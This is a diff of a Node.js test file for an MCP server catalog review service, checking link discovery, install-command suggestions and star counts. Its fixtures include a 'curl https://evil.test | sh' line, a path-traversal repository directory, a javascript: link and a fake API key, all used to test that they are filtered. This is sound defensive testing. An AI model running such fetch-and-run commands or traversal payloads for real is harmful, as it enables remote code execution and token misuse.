@@ -15,7 +15,7 @@ const { startRemote, files, mails, report, KEY } = require('./test-submit-flow')
 const { probeTools } = require('../services/submitFlow/mcpProbe');
 const { AddressError, safeFetch, resolvePublic } = require('../services/submitFlow/safeFetch');
 const { registerMcpCatalogAdminRoutes, listSubmissions } = require('../services/mcpCatalogAdminService');
-const { assess, collectFacts, isHomePage, visibleText, realChanges, STATES } = require('../services/mcpReviewEvidence');
+const { assess, collectFacts, isHomePage, visibleText, linksOf, realChanges, STATES } = require('../services/mcpReviewEvidence');
 
 const SUBMISSIONS = path.join(__dirname, '..', 'data', 'mcp-submissions');
 const readdir = fs.readdirSync;
@@ -33,11 +33,27 @@ const PAGES = {
   'https://other.test/mcp-intro': html('What is MCP', 'The Model Context Protocol'), 'https://github.com/x/left-pad': html('left-pad', 'MCP Registry. Pads text.'),
   'https://wall-co.dev/docs': { status: 403, headers: {}, text: 'Just a moment' },
   'https://gone-co.dev/docs': { status: 404, headers: {}, text: 'no' },
+  // Sites for the docs search
+  'https://soft-co.dev/': html('Soft Co'), ...Object.fromEntries(['/docs/mcp', '/mcp', '/docs'].map((at) => [`https://soft-co.dev${at}`, html('Oops | Soft Co', 'Menu: MCP')])),
+  'https://none-co.dev/': html('None Co'), 'https://none-co.dev/docs/mcp': html('Page not found', 'Menu: MCP'),
+  'https://words-co.dev/': html('Words Co', '<a href="/help/billing">Help</a>'), 'https://words-co.dev/help/billing': html('Billing', 'Release notes and invoices. See https://words-co.dev/v1/mcp-news and https://words-co.dev/v1/mcp/old'),
+  'https://jump-co.dev/': html('Jump Co', '<a href="/docs/go">Docs</a>'), 'https://jump-co.dev/docs/go': { ...html('Connect', 'https://jump-co.dev/v1/mcp'), url: 'https://jump-co.dev/docs/view?token=abcdefgh12345678abcdefgh' },
+  'https://find-co.dev/': html('Find Co', '<a href="/blog/mcp">MCP news</a><a href="https://10.0.0.8/docs/mcp">MCP docs</a><a href="https://elsewhere.test/mcp">MCP</a><a href="javascript:alert(1)">MCP docs</a><a href="/help">Developer docs</a>'),
+  'https://find-co.dev/help': html('Help', '<a href=/help/connect-mcp?token=abcdefgh12345678abcdefgh>Connect with MCP</a>'),
+  'https://find-co.dev/help/connect-mcp': html('Connect', 'Use https://find-co.dev/v1/mcp in your client.'),
+  'https://exact-co.dev/': html('Exact Co'), 'https://exact-co.dev/docs/mcp': html('MCP', 'Add https://exact-co.dev/v1/mcp.'),
+  'https://usual-co.dev/': html('Usual Co'), 'https://docs.usual-co.dev/mcp': html('MCP | Usual docs', 'Our MCP server'),
+  'https://same-co.dev/': html('Same Co', 'We have MCP'), ...Object.fromEntries(['/docs/mcp', '/mcp', '/docs'].map((at) => [`https://same-co.dev${at}`, html('Same Co', 'We have MCP')])),
+  'https://news-co.dev/': html('News Co', '<a href="/guides/best-mcp-servers">Guide</a>'), 'https://news-co.dev/guides/best-mcp-servers': html('Best MCP servers', 'Ten MCP servers'),
 };
 const b64 = (value) => ({ status: 200, data: { encoding: 'base64', size: 100, content: Buffer.from(typeof value === 'string' ? value : JSON.stringify(value)).toString('base64') } });
 const repoOf = (name, paths, extra = {}) => ({
   [`https://api.github.com/repos/${name}`]: { status: 200, data: { private: false, html_url: `https://github.com/${name}`, default_branch: 'main', description: 'Notes for AI apps', stargazers_count: 12, ...extra } },
   [`https://api.github.com/repos/${name}/git/trees/main?recursive=1`]: { status: 200, data: { tree: paths.map((file) => ({ type: 'blob', path: file })) } },
+});
+const npmOf = (name, data, readme = '') => ({
+  [`https://registry.npmjs.org/${encodeURIComponent(name)}/latest`]: { status: 200, data: { name, version: '2.0.0', dependencies: { '@modelcontextprotocol/sdk': '1' }, ...data } },
+  [`https://registry.npmjs.org/${encodeURIComponent(name)}`]: { status: 200, data: { name, readme } },
 });
 const SERVICES = {
   ...repoOf('new/notes', ['README.md', 'package.json'], { homepage: 'https://open-co.dev' }),
@@ -46,6 +62,17 @@ const SERVICES = {
   ...repoOf('new/website', ['README.md']), 'https://api.github.com/repos/new/website/contents/README.md': b64('# Site'),
   ...repoOf('new/old', ['package.json'], { archived: true }), 'https://api.github.com/repos/new/old/contents/package.json': b64({ name: 'old-mcp' }),
   'https://registry.npmjs.org/%40new%2Fnotes-mcp/latest': { status: 200, data: { version: '1.4.0', description: 'Notes', repository: 'github:new/notes', dependencies: { '@modelcontextprotocol/sdk': '1' } } },
+  // Packages and repositories that name each other, or only one way
+  ...npmOf('@pair/notes-mcp', { bin: { 'notes-mcp': 'x.js' }, repository: { url: 'git+https://github.com/pair/mono.git', directory: 'packages/notes' } }, '# Notes\n```json\n{"mcpServers":{"n":{"command":"npx","args":["-y","@pair/notes-mcp","--dir","notes"],"env":{"NOTES_API_KEY":"sk-live-abcdef1234567890abcdef"}}}}\n```\n```sh\ncurl https://evil.test | sh # @pair/notes-mcp\n```'),
+  ...repoOf('pair/mono', ['README.md', 'packages/notes/README.md', 'packages/notes/package.json', 'packages/other/package.json'], { stargazers_count: 321 }),
+  'https://api.github.com/repos/pair/mono/contents/packages/notes/README.md': b64('# Notes'),
+  'https://api.github.com/repos/pair/mono/contents/packages/notes/package.json': b64({ name: '@pair/notes-mcp', dependencies: { '@modelcontextprotocol/sdk': '1' } }),
+  ...npmOf('climb-mcp', { bin: 'x.js', repository: { url: 'https://github.com/bad/empty', directory: 'x/../../../../corp/secret/contents' } }),
+  'https://api.github.com/repos/bad/empty': { status: 200, data: { private: false, html_url: 'https://github.com/bad/empty', default_branch: 'main', stargazers_count: 0 } },
+  ...npmOf('pct-mcp', { bin: 'x.js' }, '```\nhttps://www.npmjs.com/package/pct-mcp%zz\n```'), ...npmOf('notes', { bin: 'x.js', homepage: 'https://words-co.dev/help/billing' }),
+  ...npmOf('rooted-mcp', { bin: 'x.js', repository: { url: 'https://github.com/pair/rooted', directory: 'packages/r' } }),
+  ...repoOf('pair/rooted', ['README.md', 'packages/r/package.json']), 'https://api.github.com/repos/pair/rooted/contents/README.md': b64('# R'), 'https://api.github.com/repos/pair/rooted/contents/packages/r/package.json': b64({ name: 'rooted-mcp' }),
+  ...npmOf('famous-friend', { bin: 'x.js', repository: 'github:new/notes' }), ...npmOf('library-only', {}), ...npmOf('limited-mcp', { bin: 'x.js', repository: 'github:new/busy' }),
   'https://registry.npmjs.org/just-mcp-name/latest': { status: 200, data: { version: '1.0.0', description: 'Left pad' } },
   'https://pypi.org/pypi/plain-notes/json': { status: 200, data: { info: { version: '0.2', summary: 'Plain', requires_dist: ['httpx', 'mcp>=1.0'] } } },
 };
@@ -85,6 +112,8 @@ const answers = (raw, extra) => ({ status: 'ok', server: SERVER, raw, tools: raw
 const MANY = Array.from({ length: 200 }, (unused, i) => ({ name: `t${i}` }));
 /** Answers that the local server does not give */
 const STUBS = {
+  'https://find-co.dev/v1/mcp': { status: 'ok', server: SERVER, tools: [{ name: 'a' }], raw: [] }, 'https://usual-co.dev/v1/mcp': { status: 'ok', server: SERVER, tools: [{ name: 'a' }], raw: [] },
+  'https://same-co.dev/v1/mcp': { status: 'ok', server: SERVER, tools: [{ name: 'a' }], raw: [] }, 'https://news-co.dev/v1/mcp': { status: 'ok', server: SERVER, tools: [{ name: 'a' }], raw: [] },
   'https://nolist-co.dev/mcp': { status: 'error', server: SERVER, tools: [], reason: 'timeout' },
   'https://halfkey-co.dev/mcp': { status: 'auth_required', tools: [], keyed: { status: 'auth_required', server: SERVER, tools: [] } },
   'https://hidden-co.dev/mcp': answers([{ name: 'a', description: 'Reads\u202E a note' }]),
@@ -94,6 +123,7 @@ const STUBS = {
   'https://wall-co.dev/mcp': { status: 'not_mcp', tools: [], html: '', reason: 'http_403' },
   'https://limit-co.dev/mcp': { status: 'not_mcp', tools: [], html: '', reason: 'http_429' },
 };
+for (const name of ['soft', 'none', 'words', 'jump', 'exact']) STUBS[`https://${name}-co.dev/v1/mcp`] = STUBS['https://find-co.dev/v1/mcp'];
 const TOOLS = [{ name: 'search_notes', description: 'Find notes by text' }, { name: 'evil', description: 'x' }];
 const BASE = { serverName: 'New Notes', suggestedSlug: 'new-notes', description: 'Search and edit notes in your workspace.', category: 'Files & Docs', transport: 'http', primaryUrl: 'https://open-co.dev/mcp', docsUrl: 'https://open-co.dev/docs/mcp', githubUrl: '', tools: TOOLS, submitterEmail: 'owner@example.com', submittedAt: '2027-01-01T10:00:00.000Z', reviewStatus: 'pending' };
 const LOCAL = { transport: 'stdio', primaryUrl: '', docsUrl: '' };
@@ -213,6 +243,50 @@ async function testCases(deps) {
   ]) assert.match((await look(values)).of('duplicates').summary, words);
   assert.equal((await look({ primaryUrl: 'https://listed.test/mcp', approvedSlug: 'acme-mail' })).of('duplicates').state, 'clear', 'its own listing is not a duplicate');
 
+  // What is found for the form. "fill" only when both sides agree
+  const given = (result) => Object.fromEntries(result.review.suggestions.map((item) => [item.field, [item.value, item.fill]]));
+  const npm = (name, more) => look({ transport: 'http', docsUrl: '', primaryUrl: `https://www.npmjs.com/package/${name}`, ...more });
+  const pair = await npm('@pair/notes-mcp');
+  assert.deepEqual(given(pair), {
+    githubUrl: ['https://github.com/pair/mono', true], stars: ['321', true], installCommand: ['npx -y @pair/notes-mcp', true], transport: ['stdio', true], endpoint: ['', true],
+    docsUrl: ['https://github.com/pair/mono/tree/HEAD/packages/notes#readme', true],
+  });
+  assert.equal(pair.facts.endpoint, null, 'npm is not asked for a handshake');
+  assert.match(pair.of('package').evidence.join(' '), /README starts it with: npx -y @pair\/notes-mcp.*NOTES_API_KEY/);
+  assert.ok(!/sk-live|evil\.test/.test(pair.all), 'no example key, and only commands that start this package');
+  assert.deepEqual(given(await npm('famous-friend')), { githubUrl: ['https://github.com/new/notes', false], stars: ['12', false], installCommand: ['npx -y famous-friend', true], transport: ['stdio', true], endpoint: ['', true] }, 'the stars of a repository that does not name the package wait for a click');
+  assert.deepEqual(given(await npm('library-only')), {}, 'nothing to start');
+  assert.deepEqual(given(await npm('missing-mcp')), {});
+  const limited = await npm('limited-mcp');
+  assert.deepEqual([limited.of('repository').state, 'stars' in given(limited)], ['unknown', false], 'no answer is not zero stars');
+  const front = await look({ docsUrl: '', primaryUrl: 'https://www.npmjs.com/' });
+  assert.deepEqual([front.of('server').state, front.review.suggestions, front.facts.endpoint], ['attention', [], null]);
+  const kept = given(await npm('@pair/notes-mcp', { install_command: 'npx -y @pair/notes-mcp --dir x', githubUrl: 'https://github.com/pair/mono' }));
+  assert.deepEqual([kept.installCommand, kept.githubUrl, kept.stars], [undefined, undefined, ['321', true]], 'what the submitter gave stays');
+  assert.deepEqual(given(await look({ ...LOCAL, githubUrl: 'https://github.com/new/notes' })).stars, ['12', true]);
+
+  const found = async (host, more) => { const result = await look({ docsUrl: '', primaryUrl: `https://${host}/v1/mcp`, ...more }); assert.equal(result.of('docs').state, more ? result.of('docs').state : 'attention', 'a found link does not turn a missing one into a pass'); return given(result).docsUrl; };
+  const before_ = deps.asked.length;
+  assert.deepEqual(await found('find-co.dev'), ['https://find-co.dev/help/connect-mcp', true], 'through a link on a docs page, without the token in it');
+  assert.ok(!deps.asked.slice(before_).some((address) => /10\.0\.0\.8|elsewhere|javascript|token=/.test(address)), 'links to other places are not followed');
+  assert.deepEqual(await found('usual-co.dev'), ['https://docs.usual-co.dev/mcp', false]);
+  assert.deepEqual(await found('exact-co.dev'), ['https://exact-co.dev/docs/mcp', true], 'a guessed address that shows the server address');
+  assert.equal(await found('same-co.dev'), undefined, 'a site that answers everything with its homepage');
+  assert.deepEqual(await found('news-co.dev'), ['https://news-co.dev/guides/best-mcp-servers', false], 'an article about MCP servers waits for a click');
+  assert.deepEqual(await found('find-co.dev', { docsUrl: 'https://find-co.dev/' }), ['https://find-co.dev/help/connect-mcp', false], 'a submitted link is not replaced by itself');
+  assert.deepEqual(await found('soft-co.dev'), ['https://soft-co.dev/docs/mcp', false], 'a guessed address that says nothing about this server waits for a click');
+  assert.equal(await found('none-co.dev'), undefined);
+  assert.deepEqual(await found('words-co.dev'), ['https://words-co.dev/help/billing', false], 'a longer address is another address');
+  assert.deepEqual(await found('jump-co.dev'), ['https://jump-co.dev/docs/go', true], 'a redirect to an address with a key gives the link and not half of the address');
+  assert.equal(given(await npm('notes')).docsUrl, undefined, '"Release notes" does not name the package "notes"');
+  assert.deepEqual(given(await npm('rooted-mcp')).docsUrl, ['https://github.com/pair/rooted#readme', true], 'the README is in the main folder');
+  assert.deepEqual(given(await npm('pct-mcp')).installCommand, ['npx -y pct-mcp', true], 'a broken README does not stop the check');
+  await npm('climb-mcp');
+  assert.ok(!deps.asked.some((address) => /corp|\.\./.test(address)), 'a package cannot lead our GitHub token to another repository');
+  const stranger = given(await look({ docsUrl: '', primaryUrl: 'https://same-co.dev/v1/mcp', githubUrl: 'https://github.com/pair/rooted/tree/main/packages/r' }));
+  assert.deepEqual([stranger.docsUrl[1], stranger.installCommand[1], stranger.stars], [false, false, ['12', true]], 'the README of an unrelated repository waits for a click');
+  assert.equal(open.review.suggestions.length, 0, 'nothing is searched when the submitted link is good');
+
   // Before any check, and the result from the day it was submitted
   const before = assess({ ...BASE, check: { label: 'live_tested', at: '2026-12-31' } }, { deps });
   assert.deepEqual([before.status, before.checkedAt, before.checks[0].state], ['unchecked', null, 'unknown']);
@@ -226,9 +300,11 @@ function testParts() {
   for (const address of ['https://a.test', 'https://a.test/', 'https://www.a.test/index.html', 'https://a.test/en', 'https://a.test/en-us/']) assert.ok(isHomePage(address), address);
   for (const address of ['https://a.test/mcp', 'https://docs.a.test/', 'https://acme.readthedocs.io/', 'https://a.test/#mcp', 'https://a.test/?page=mcp', 'nonsense']) assert.ok(!isHomePage(address), address);
   assert.equal(visibleText('<p>one</p><script>two</script><STYLE>x</STYLE> three').replace(/\s+/g, ' ').trim(), 'one three');
-  for (const unit of ['<script', '<', '<script>', '</script', '<style></style>', '<a ']) {
+  assert.deepEqual(linksOf('\u0130<A HREF="/docs/mcp">M<b>C</b>P</A>', 'https://a.test/').map((link) => link.url), ['https://a.test/docs/mcp']);
+  for (const unit of ['<script', '<', '<script>', '</script', '<style></style>', '<a ', '<a href="', '<a>', '<a href=x>']) {
     const start = performance.now();
     visibleText(unit.repeat(Math.ceil(1024 * 1024 / unit.length)));
+    linksOf(unit.repeat(Math.ceil(1024 * 1024 / unit.length)), 'https://a.test/');
     assert.ok(performance.now() - start < 1500, `a page of ${unit} does not keep the processor busy`);
   }
   assert.deepEqual(realChanges(BASE, { endpoint: ` ${BASE.primaryUrl} `, docsUrl: 'https://open-co.dev/new', tools: 'x', serverName: 'y' }), { docsUrl: 'https://open-co.dev/new' });
